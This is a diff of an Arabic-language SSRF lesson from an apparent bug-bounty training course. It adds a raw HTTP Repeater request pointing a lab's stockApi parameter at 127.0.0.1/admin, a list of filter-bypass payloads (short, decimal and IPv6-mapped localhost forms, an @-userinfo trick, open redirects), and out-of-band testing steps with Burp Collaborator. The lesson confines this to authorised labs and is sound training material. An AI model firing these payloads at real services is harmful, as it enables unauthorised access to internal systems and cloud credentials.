@@ -80,10 +80,20 @@ flowchart LR
 - في مراجعة الكود (`CAP-01`): ابحث عن `requests.get`, `urllib`, `axios`, `fetch`, وتأكد من عدم تمرير مدخل غير مفحوص.
 - **ضابط سلامة صارم:** لا تحاول سحب بيانات اعتماد سحابية حقيقية أو فحص منافذ الشبكة الداخلية لبرنامج إنتاج! في `Bug Bounty` التزم بتوجيهات `ROE` واستخدم نطاقات اختبار مصرح بها أو تواصل مع `Triage` فور تأكيد المؤشر الأولي.
 
-## خطوات التطبيق العملية
+## خطوات التطبيق العملية (`Burp Collaborator` + طلبات خام في `LAB-009`)
 
-1. أكمل الدروس التمهيدية لقسم `SSRF` في `PortSwigger Academy` (`LAB-009`).
-2. راجع الدالة المعطاة في [exercises.md](exercises.md) وحوّلها لدالة تقيد المخطط وتتحقق من `ipaddress` بعد الحل مع تعطيل `Redirects`.
+1. حلّ المختبرات الثلاثة المحددة في [LAB-009](../../../02_labs/remote/LAB-009/brief.md) (`Solved`): `against localhost`، `against back-end system`، و`blacklist-based filter`.
+2. **طلب `HTTP` خام في `Repeater` (مختبر `LAB-009`):**
+```http
+POST /product/stock HTTP/1.1
+Host: YOUR-LAB-ID.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+
+stockApi=http://127.0.0.1/admin
+```
+3. **حمولات تجاوز القوائم السوداء الشائعة في المختبر فقط:** `http://127.1/` · `http://[::1]/` · `http://[::ffff:127.0.0.1]/` · `http://2130706433/` (التمثيل العشري) · `http://allowed.invalid@127.0.0.1/` · أو `Open Redirect` (`302`) نحو `127.0.0.1`.
+4. **لـ `Blind SSRF`:** استخدم **`Burp Collaborator`** (أو **`Interactsh`** مجانًا) ← انسخ النطاق الفريد ← ضعه في `Referer`/`webhook`/`avatar_url` ← راقب وصول `DNS`/`HTTP` في `Poll now`. *(تذكّر: `DNS` وحده غالبًا `Informative/Low` ما لم تثبت أثرًا داخليًا!).*
+5. **تقارير حقيقية للتشريح:** [GitLab #632101](https://hackerone.com/reports/632101) (`DNS Rebinding`) · [Omise #508459](https://hackerone.com/reports/508459) (`Webhook -> AWS Keys`) · [HackerOne #2301565](https://hackerone.com/reports/2301565) (`IPv6-mapped IPv4`).
 
 ## المختبر ورابطه وطريقة تشغيله
 
@@ -109,9 +119,9 @@ flowchart LR
 
 - `SRC-0024`: [OWASP Top 10:2021](https://owasp.org/Top10/2021) (`A10:2021 SSRF`).
 - `SRC-0027`: [OWASP API Security Top 10 (2023)](https://owasp.org/API-Security/editions/2023/en/0x00-header/) (`API7:2023 SSRF`).
-- `SRC-0033`: [OWASP SSRF Prevention Cheat Sheet](http://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html).
+- `SRC-0033`: [OWASP SSRF Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html).
 - `SRC-0063`: [PortSwigger Web Security Academy](https://portswigger.net/web-security/all-materials).
 
-## شرط الإتقان القابل للقياس
+## شرط الإتقان القابل للقياس (`Hunting-First`)
 
-تُعد متقنًا لهذا الدرس إذا استطعت: (1) شرح `In-Band` مقابل `Blind SSRF` دون تضخيم، (2) سرد 3 أسباب لفشل الفلتر النصي، (3) تصميم معمارية جلب روابط معزولة من 4 طبقات، و(4) تحقيق `>= 4/5` في [self-check.md](self-check.md).
+تُعد متقنًا عند: **(1)** حل مختبرات `SSRF` الثلاثة المحددة في `LAB-009` (`Solved`)، **(2)** تشغيل **`Collaborator` / `Interactsh`** لإثبات تفاعل `OOB`، **(3)** حفظ طلب `HTTP` خام يوضح تجاوز الفلتر مع تفريق صادق بين `Blind` و`In-Band`، و**(4)** تحقيق `>= 4/5` في [self-check.md](self-check.md). *(المعمارية الدفاعية بونص اختياري).*
